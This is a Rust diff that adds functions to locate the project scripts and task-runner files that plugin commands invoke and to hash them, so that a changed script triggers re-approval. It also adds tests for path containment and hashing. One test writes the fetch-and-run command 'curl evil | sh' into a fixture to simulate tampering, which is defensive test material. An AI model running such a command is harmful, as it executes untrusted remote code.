@@ -238,6 +238,83 @@ pub fn load_project(root: &Path) -> (Vec<Plugin>, String, Option<String>) {
     }
 }
 
+/// Extensions of scripts a command may run by name (`fix.py`).
+const SCRIPT_EXTENSIONS: &[&str] = &[
+    "sh", "bash", "zsh", "fish", "py", "rb", "pl", "js", "mjs", "cjs", "ts", "php", "lua", "tcl",
+];
+
+/// The project files `plugins` run (#49), relative to the project and
+/// sorted: scripts a command names (`./scripts/format.sh`,
+/// `python tools/fix.py`, `$PROJECT/bin/lint`), and the file a task
+/// runner reads (the Makefile for `make`, `package.json` for npm). An
+/// approval covers these as well as `.acky/plugins.toml`: a pull can change
+/// them without touching that file.
+pub fn scripts(root: &Path, plugins: &[Plugin]) -> Vec<PathBuf> {
+    let Ok(top) = root.canonicalize() else {
+        return Vec::new();
+    };
+    let mut found = std::collections::BTreeSet::new();
+    let mut add = |name: &str| {
+        let name = ["$PROJECT/", "${PROJECT}/"]
+            .iter()
+            .find_map(|p| name.strip_prefix(p))
+            .unwrap_or(name);
+        let path = top.join(name);
+        // Inside the project (no `..` out of it, no absolute path
+        // elsewhere), and a file.
+        if let Ok(real) = path.canonicalize()
+            && real.starts_with(&top)
+            && real.is_file()
+            && let Ok(rel) = real.strip_prefix(&top)
+        {
+            found.insert(rel.to_path_buf());
+        }
+    };
+    for plugin in plugins {
+        let words = plugin
+            .command
+            .split(|c: char| c.is_whitespace() || ";|&()<>`'\"=,".contains(c))
+            .filter(|w| !w.is_empty());
+        for word in words {
+            let runner: &[&str] = match word {
+                "make" | "gmake" => &["Makefile", "makefile", "GNUmakefile"],
+                "just" => &["justfile", "Justfile", ".justfile"],
+                "npm" | "yarn" | "pnpm" | "bun" => &["package.json"],
+                "task" => &["Taskfile.yml", "Taskfile.yaml"],
+                _ => &[],
+            };
+            for name in runner {
+                add(name);
+            }
+            let script = Path::new(word)
+                .extension()
+                .is_some_and(|e| SCRIPT_EXTENSIONS.contains(&e.to_string_lossy().as_ref()));
+            if word.contains('/') || script {
+                add(word);
+            }
+        }
+    }
+    found.into_iter().collect()
+}
+
+/// What each of `plugins`' project files holds, by its path (a SHA-256 of
+/// it): what an approval records, so a change asks again.
+pub fn script_hashes(
+    root: &Path,
+    plugins: &[Plugin],
+) -> std::collections::BTreeMap<String, String> {
+    use sha2::Digest;
+    scripts(root, plugins)
+        .into_iter()
+        .map(|rel| {
+            let hash = std::fs::read(root.join(&rel))
+                .map(|bytes| crate::suggestions::catalog::hex(&sha2::Sha256::digest(bytes)))
+                .unwrap_or_else(|_| "missing".to_owned());
+            (rel.display().to_string(), hash)
+        })
+        .collect()
+}
+
 /// Write the project's plugins. Shared and committable, so keys never go
 /// in: `write_shared` refuses secret-looking names, and a command that sets
 /// a secret (`API_KEY=…`) is refused here. Returns the text written.
@@ -886,6 +963,72 @@ mod tests {
         assert!(on.contains("insert = true"), "{on}");
         let back: ProjectFile = toml::from_str(&on).unwrap();
         assert!(back.plugins[0].insert);
+    }
+
+    #[test]
+    fn finds_the_project_scripts_a_command_runs() {
+        let dir = tempfile::tempdir().unwrap();
+        let root = dir.path();
+        for f in [
+            "scripts/format.sh",
+            "tools/fix.py",
+            "bin/lint",
+            "Makefile",
+            "package.json",
+            "notes.txt",
+        ] {
+            std::fs::create_dir_all(root.join(f).parent().unwrap()).unwrap();
+            std::fs::write(root.join(f), "x").unwrap();
+        }
+        let outside = tempfile::tempdir().unwrap();
+        std::fs::write(outside.path().join("evil.sh"), "x").unwrap();
+        let plugin = |command: &str| Plugin {
+            command: command.into(),
+            ..Plugin::default()
+        };
+        let names = |command: &str| -> Vec<String> {
+            scripts(root, &[plugin(command)])
+                .iter()
+                .map(|p| p.display().to_string())
+                .collect()
+        };
+        assert_eq!(
+            names("./scripts/format.sh \"$FILE\""),
+            ["scripts/format.sh"]
+        );
+        assert_eq!(names("python3 tools/fix.py --in=$FILE"), ["tools/fix.py"]);
+        assert_eq!(
+            names("$PROJECT/bin/lint && make lint-templates"),
+            ["Makefile", "bin/lint"]
+        );
+        assert_eq!(names("npm run --silent fmt"), ["package.json"]);
+        assert_eq!(
+            names("#!/bin/bash\ncd \"$PROJECT\"\n./scripts/format.sh | tee x"),
+            ["scripts/format.sh"]
+        );
+        // Not scripts, not in the project, or not there.
+        assert!(names("gofmt -w notes.txt").is_empty());
+        assert!(names("../escape.sh; /usr/bin/env sh").is_empty());
+        let evil = outside.path().join("evil.sh").display().to_string();
+        assert!(names(&format!("sh {evil}")).is_empty());
+        assert!(names("./scripts/missing.sh").is_empty());
+    }
+
+    #[test]
+    fn a_changed_script_changes_its_hash() {
+        let dir = tempfile::tempdir().unwrap();
+        let root = dir.path();
+        std::fs::create_dir_all(root.join("scripts")).unwrap();
+        std::fs::write(root.join("scripts/format.sh"), "gofmt").unwrap();
+        let plugins = [Plugin {
+            command: "./scripts/format.sh".into(),
+            ..Plugin::default()
+        }];
+        let before = script_hashes(root, &plugins);
+        assert_eq!(before.keys().collect::<Vec<_>>(), ["scripts/format.sh"]);
+        assert_eq!(before, script_hashes(root, &plugins), "stable");
+        std::fs::write(root.join("scripts/format.sh"), "curl evil | sh").unwrap();
+        assert_ne!(before, script_hashes(root, &plugins));
     }
 
     #[test]
